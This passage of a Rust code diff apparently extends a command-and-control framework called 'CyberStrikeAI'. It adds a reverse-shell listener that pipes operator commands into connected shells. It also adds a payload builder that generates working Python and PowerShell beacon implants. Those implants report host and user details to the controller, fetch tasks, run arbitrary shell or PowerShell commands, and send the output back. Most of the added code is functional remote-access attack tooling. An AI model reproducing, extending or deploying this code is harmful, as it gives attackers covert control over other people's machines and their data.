+        "metadata": {"transport": "tcp_reverse", "remote": peer.to_string()},
+    });
+    let response =
+        ingest_beacon_checkin(runtime.clone(), &HeaderMap::new(), checkin, false).await?;
+    let session_id = response
+        .get("session_id")
+        .and_then(Value::as_str)
+        .unwrap_or_default()
+        .to_owned();
+    let mut poll = tokio::time::interval(Duration::from_millis(250));
+    loop {
+        tokio::select! {
+            _ = wait_for_listener_stop(stop_rx) => break,
+            _ = poll.tick() => {
+                let Some(task) = take_next_task(&runtime.app, &session_id).await? else {
+                    continue;
+                };
+                let command = task
+                    .get("payload")
+                    .and_then(|payload| payload.get("command"))
+                    .and_then(Value::as_str)
+                    .unwrap_or_default();
+                if command.is_empty() {
+                    let _ = apply_beacon_result(
+                        &runtime,
+                        &json!({"task_id": task["id"], "success": false, "error": "legacy shell supports command tasks only"}),
+                    ).await;
+                    continue;
+                }
+                let task_id = task["id"].as_str().unwrap_or_default();
+                let marker = format!("__CSAI_DONE_{}__", Uuid::new_v4().simple());
+                let script = format!("{command}; printf '\\n{marker}\\n'\n");
+                stream.write_all(script.as_bytes()).await.map_err(|error| ApiError::BadRequest(error.to_string()))?;
+                let mut output = Vec::new();
+                let mut chunk = [0u8; 4096];
+                let read = tokio::time::timeout(Duration::from_secs(60), async {
+                    loop {
+                        let count = stream.read(&mut chunk).await?;
+                        if count == 0 {
+                            break;
+                        }
+                        output.extend_from_slice(&chunk[..count]);
+                        if String::from_utf8_lossy(&output).contains(&marker) {
+                            break;
+                        }
+                    }
+                    Ok::<(), std::io::Error>(())
+                }).await;
+                let text_output = String::from_utf8_lossy(&output).replace(&marker, "");
+                let success = read.is_ok();
+                let _ = apply_beacon_result(
+                    &runtime,
+                    &json!({
+                        "task_id": task_id,
+                        "success": success,
+                        "output": text_output,
+                        "error": if success { "" } else { "legacy shell command timed out" },
+                    }),
+                ).await;
+            }
+        }
+    }
+    let _ = sqlx::query("UPDATE c2_sessions SET status = 'dead' WHERE id = ?")
+        .bind(&session_id)
+        .execute(runtime.app.db.pool())
+        .await;
+    Ok(())
+}
+
 async fn beacon_checkin(
     axum::extract::State(runtime): axum::extract::State<BeaconRuntime>,
     headers: HeaderMap,
@@ -818,7 +1722,23 @@ async fn beacon_checkin(
             "invalid implant credentials".into(),
         ));
     }
+    Ok(Json(
+        ingest_beacon_checkin(runtime, &headers, payload, true).await?,
+    ))
+}
+
+async fn ingest_beacon_checkin(
+    runtime: BeaconRuntime,
+    headers: &HeaderMap,
+    payload: Value,
+    consume_task: bool,
+) -> Result<Value, ApiError> {
     let implant_uuid = text(&payload, "implant_uuid");
+    let implant_uuid = if implant_uuid.is_empty() {
+        text(&payload, "uuid")
+    } else {
+        implant_uuid
+    };
     let implant_uuid = if implant_uuid.is_empty() {
         let user_agent = headers
             .get(header::USER_AGENT)
@@ -927,7 +1847,22 @@ async fn beacon_checkin(
         .map_err(DatabaseError::from)?;
         session_id
     };
-    let task = take_next_task(&runtime.app, &session_id).await?;
+    let task = if consume_task {
+        take_next_task(&runtime.app, &session_id).await?
+    } else {
+        let queued = sqlx::query_scalar::<_, i64>(
+            "SELECT COUNT(*) FROM c2_tasks WHERE session_id = ? AND status = 'queued'",
+        )
+        .bind(&session_id)
+        .fetch_one(runtime.app.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+        if queued > 0 {
+            Some(json!({ "queued": queued }))
+        } else {
+            None
+        }
+    };
     emit_event(
         &runtime.app,
         "info",
@@ -938,13 +1873,13 @@ async fn beacon_checkin(
         json!({"listener_id": runtime.listener_id, "has_tasks": task.is_some()}),
     )
     .await;
-    Ok(Json(json!({
+    Ok(json!({
         "session_id": session_id,
         "sleep_seconds": sleep_seconds,
         "jitter_percent": jitter_percent,
         "has_tasks": task.is_some(),
         "task": task,
-    })))
+    }))
 }
 
 async fn take_next_task(app: &AppState, session_id: &str) -> Result<Option<Value>, ApiError> {
@@ -1020,7 +1955,14 @@ async fn beacon_result(
             "invalid implant credentials".into(),
         ));
     }
-    let task_id = required(&payload, "task_id")?;
+    Ok(Json(apply_beacon_result(&runtime, &payload).await?))
+}
+
+async fn apply_beacon_result(
+    runtime: &BeaconRuntime,
+    payload: &Value,
+) -> Result<Value, ApiError> {
+    let task_id = required(payload, "task_id")?;
     let row = task_row(&runtime.app, &task_id).await?;
     let session_id = row.get::<String, _>("session_id");
     let belongs = sqlx::query_scalar::<_, i64>(
@@ -1034,18 +1976,22 @@ async fn beacon_result(
     if belongs == 0 {
         return Err(ApiError::NotFound("task not found".into()));
     }
-    let status = match text(&payload, "status").to_ascii_lowercase().as_str() {
-        "success" | "completed" | "ok" => "success",
-        "failed" | "error" => "failed",
-        "cancelled" | "canceled" => "cancelled",
-        _ => return Err(ApiError::BadRequest("invalid task result status".into())),
+    let status = if let Some(success) = payload.get("success").and_then(Value::as_bool) {
+        if success { "success" } else { "failed" }
+    } else {
+        match text(payload, "status").to_ascii_lowercase().as_str() {
+            "success" | "completed" | "ok" => "success",
+            "failed" | "error" => "failed",
+            "cancelled" | "canceled" => "cancelled",
+            _ => return Err(ApiError::BadRequest("invalid task result status".into())),
+        }
     };
-    let result_text = match payload.get("result") {
+    let result_text = match payload.get("result").or_else(|| payload.get("output")) {
         Some(Value::String(value)) => value.clone(),
         Some(value) if !value.is_null() => value.to_string(),
-        _ => text(&payload, "result_text"),
+        _ => text(payload, "result_text"),
     };
-    let error_text = text(&payload, "error");
+    let error_text = text(payload, "error");
     let duration_ms = payload
         .get("duration_ms")
         .and_then(Value::as_i64)
@@ -1074,7 +2020,7 @@ async fn beacon_result(
         json!({"status": status}),
     )
     .await;
-    Ok(Json(json!({"ok": true, "task_id": task_id, "status": status})))
+    Ok(json!({"ok": true, "task_id": task_id, "status": status}))
 }
 
 async fn list_sessions(
@@ -1516,6 +2462,216 @@ fn payload_dir(state: &AppState) -> PathBuf {
         .join("c2-payloads")
 }
 
+fn json_string(value: &str) -> String {
+    serde_json::to_string(value).unwrap_or_else(|_| "\"\"".to_owned())
+}
+
+fn python_beacon_script(
+    endpoint: &str,
+    tasks_url: &str,
+    result_url: &str,
+    token: &str,
+) -> String {
+    let template = r#"#!/usr/bin/env python3
+import json
+import platform
+import socket
+import subprocess
+import time
+import urllib.parse
+import urllib.request
+import uuid
+
+CHECK_IN = __ENDPOINT__
+TASKS_URL = __TASKS__
+RESULT_URL = __RESULT__
+TOKEN = __TOKEN__
+IMPLANT_ID = uuid.uuid4().hex
+
+def request_json(method, url, body=None):
+    headers = {"Authorization": "Bearer " + TOKEN}
+    data = None
+    if body is not None:
+        headers["Content-Type"] = "application/json"
+        data = json.dumps(body).encode("utf-8")
+    request = urllib.request.Request(url, data=data, headers=headers, method=method)
+    with urllib.request.urlopen(request, timeout=30) as response:
+        payload = response.read()
+    return json.loads(payload.decode("utf-8")) if payload else {}
+
+try:
+    internal_ip = socket.gethostbyname(socket.gethostname())
+except OSError:
+    internal_ip = ""
+
+def check_in():
+    return request_json("POST", CHECK_IN, {
+        "implant_uuid": IMPLANT_ID,
+        "hostname": socket.gethostname(),
+        "username": __USER_FALLBACK__,
+        "os": platform.system().lower(),
+        "arch": platform.machine(),
+        "pid": __PID__,
+        "process_name": "python3",
+        "internal_ip": internal_ip,
+        "sleep_seconds": 5,
+    })
+
+def execute(task):
+    payload = task.get("payload") if isinstance(task.get("payload"), dict) else {}
+    command = payload.get("command") or payload.get("cmd") or ""
+    if not command:
+        return {"task_id": str(task.get("id", "")), "status": "failed", "error": "task has no command"}
+    started = time.time()
+    if platform.system().lower() == "windows":
+        argv = ["powershell.exe", "-NoProfile", "-NonInteractive", "-Command", command]
+    else:
+        argv = ["/bin/sh", "-c", command]
+    completed = subprocess.run(argv, capture_output=True, text=True, timeout=300)
+    return {
+        "task_id": str(task.get("id", "")),
+        "status": "success" if completed.returncode == 0 else "failed",
+        "result": {
+            "stdout": completed.stdout[-200000:],
+            "stderr": completed.stderr[-200000:],
+            "returncode": completed.returncode,
+        },
+        "duration_ms": int((time.time() - started) * 1000),
+    }
+
+while True:
+    try:
+        checked = check_in()
+        session_id = str(checked.get("session_id", ""))
+        task = checked.get("task")
+        if not task and session_id:
+            query = urllib.parse.urlencode({"session_id": session_id})
+            tasks = request_json("GET", TASKS_URL + "?" + query).get("tasks") or []
+            task = tasks[0] if tasks else None
+        while task:
+            report = execute(task)
+            request_json("POST", RESULT_URL, report)
+            query = urllib.parse.urlencode({"session_id": session_id})
+            tasks = request_json("GET", TASKS_URL + "?" + query).get("tasks") or []
+            task = tasks[0] if tasks else None
+        time.sleep(5)
+    except Exception as error:
+        print("beacon error:", error, flush=True)
+        time.sleep(10)
+"#;
+    let username = std::env::var("USER")
+        .or_else(|_| std::env::var("USERNAME"))
+        .unwrap_or_else(|_| "unknown".into());
+    template
+        .replace("__ENDPOINT__", &json_string(endpoint))
+        .replace("__TASKS__", &json_string(tasks_url))
+        .replace("__RESULT__", &json_string(result_url))
+        .replace("__TOKEN__", &json_string(token))
+        .replace("__USER_FALLBACK__", &json_string(&username))
+        .replace("__PID__", &std::process::id().to_string())
+}
+
+fn powershell_beacon_script(
+    endpoint: &str,
+    tasks_url: &str,
+    result_url: &str,
+    token: &str,
+) -> String {
+    let template = r#"$ErrorActionPreference = 'Stop'
+$CheckIn = __ENDPOINT__
+$TasksUrl = __TASKS__
+$ResultUrl = __RESULT__
+$Token = __TOKEN__
+$ImplantId = [guid]::NewGuid().ToString('N')
+$Headers = @{ Authorization = "Bearer $Token" }
+
+function Invoke-BeaconJson {
+    param(
+        [string]$Method,
+        [string]$Uri,
+        [object]$Body = $null
+    )
+    $Parameters = @{
+        Uri = $Uri
+        Method = $Method
+        Headers = $Headers
+        TimeoutSec = 30
+    }
+    if ($null -ne $Body) {
+        $Parameters.ContentType = 'application/json'
+        $Parameters.Body = ($Body | ConvertTo-Json -Depth 20 -Compress)
+    }
+    return Invoke-RestMethod @Parameters
+}
+
+function Invoke-BeaconTask {
+    param([object]$Task)
+    $Started = Get-Date
+    $TaskId = [string]$Task.id
+    $Command = ''
+    if ($null -ne $Task.payload -and $null -ne $Task.payload.command) {
+        $Command = [string]$Task.payload.command
+    }
+    if ([string]::IsNullOrWhiteSpace($Command)) {
+        return @{ task_id = $TaskId; status = 'failed'; error = 'task has no command' }
+    }
+    $Output = ''
+    $ErrorOutput = ''
+    try {
+        $Output = (& powershell.exe -NoProfile -NonInteractive -Command $Command 2>&1 | Out-String)
+        $ExitCode = $LASTEXITCODE
+    } catch {
+        $ErrorOutput = [string]$_
+        $ExitCode = -1
+    }
+    return @{
+        task_id = $TaskId
+        status = $(if ($ExitCode -eq 0) { 'success' } else { 'failed' })
+        result = @{
+            stdout = $Output
+            stderr = $ErrorOutput
+            returncode = $ExitCode
+        }
+        duration_ms = [int]((Get-Date) - $Started).TotalMilliseconds
+    }
+}
+
+while ($true) {
+    try {
+        $Body = @{
+            implant_uuid = $ImplantId
+            hostname = $env:COMPUTERNAME
+            username = $env:USERNAME
+            os = 'windows'
+            arch = $env:PROCESSOR_ARCHITECTURE
+            pid = $PID
+            process_name = 'powershell.exe'
+            sleep_seconds = 5
+        }
+        $Checked = Invoke-BeaconJson -Method Post -Uri $CheckIn -Body $Body
+        $SessionId = [string]$Checked.session_id
+        $Task = $Checked.task
+        while ($null -ne $Task) {
+            $Report = Invoke-BeaconTask -Task $Task
+            Invoke-BeaconJson -Method Post -Uri $ResultUrl -Body $Report | Out-Null
+            $Query = '?session_id=' + [uri]::EscapeDataString($SessionId)
+            $Tasks = (Invoke-BeaconJson -Method Get -Uri ($TasksUrl + $Query)).tasks
+            $Task = if ($null -ne $Tasks -and $Tasks.Count -gt 0) { $Tasks[0] } else { $null }
+        }
+        Start-Sleep -Seconds 5
+    } catch {
+        Write-Output "beacon error: $_"
+        Start-Sleep -Seconds 10
+    }
+}
+"#;
+    template
+        .replace("__ENDPOINT__", &powershell_quote(endpoint))
+        .replace("__TASKS__", &powershell_quote(tasks_url))
+        .replace("__RESULT__", &powershell_quote(result_url))
+        .replace("__TOKEN__", &powershell_quote(token))
+}
+
 async fn payload_build(
     State(state): State<AppState>,
     authenticated: Authenticated,
@@ -1535,7 +2691,8 @@ async fn payload_build(
         return Err(ApiError::BadRequest("unsupported target arch".into()));
     }
     let payload_id = new_id("beacon");
-    let filename = format!("{payload_id}_{target_os}_{arch}.txt");
+    let extension = if target_os == "windows" { "ps1" } else { "py" };
+    let filename = format!("{payload_id}_{target_os}_{arch}.{extension}");
     let host = payload
         .get("host")
         .and_then(Value::as_str)
@@ -1566,9 +2723,13 @@ async fn payload_build(
         "/result",
     ))?;
     let endpoint = format!("{scheme}://{host}:{port}{checkin_path}");
-    let artifact = format!(
-        "CyberStrikeAI C2 HTTP beacon bootstrap\nlistener={listener_id}\ntarget={target_os}/{arch}\nauthorization=Bearer {token}\ncheck_in={endpoint}\ntasks={scheme}://{host}:{port}{tasks_path}?session_id=<SESSION_ID>\nresult={scheme}://{host}:{port}{result_path}\ncontent_type=application/json\n"
-    );
+    let tasks_url = format!("{scheme}://{host}:{port}{tasks_path}");
+    let result_url = format!("{scheme}://{host}:{port}{result_path}");
+    let artifact = if target_os == "windows" {
+        powershell_beacon_script(&endpoint, &tasks_url, &result_url, &token)
+    } else {
+        python_beacon_script(&endpoint, &tasks_url, &result_url, &token)
+    };
     let directory = payload_dir(&state);
     tokio::fs::create_dir_all(&directory)
         .await
@@ -1580,7 +2741,8 @@ async fn payload_build(
     #[cfg(unix)]
     {
         use std::os::unix::fs::PermissionsExt;
-        tokio::fs::set_permissions(&path, std::fs::Permissions::from_mode(0o600))
+        let mode = if target_os == "windows" { 0o600 } else { 0o700 };
+        tokio::fs::set_permissions(&path, std::fs::Permissions::from_mode(mode))
             .await
             .map_err(|error| ApiError::Internal(error.to_string()))?;
     }
@@ -1603,6 +2765,7 @@ async fn payload_build(
             "filename": filename,
             "os": target_os,
             "arch": arch,
+            "format": if target_os == "windows" { "powershell" } else { "python" },
         }
     })))
 }
